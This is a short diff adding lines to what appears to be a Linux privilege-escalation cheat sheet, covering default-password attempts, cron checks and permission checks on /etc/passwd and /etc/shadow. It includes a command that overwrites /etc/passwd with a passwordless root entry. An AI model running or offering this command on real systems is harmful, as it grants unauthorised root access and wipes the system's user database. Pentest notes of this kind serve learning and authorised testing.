@@ -283,4 +283,11 @@ Try different default passswords such as the username itself , password , root ,
 `su tom`    
 `tom`     
 
-**Check
+**Check Cronjob ( any weird scrips running? )**    
+`crontab -l`    
+
+**Permissions for files**    
+`ls -lah /etc/passwd`    
+`ls -lah /etc/shadow`    
+if user can write into these files , just add root user and password by:   
+`echo root::0:0:root:/root:/bin/bash > /etc/passwd`    
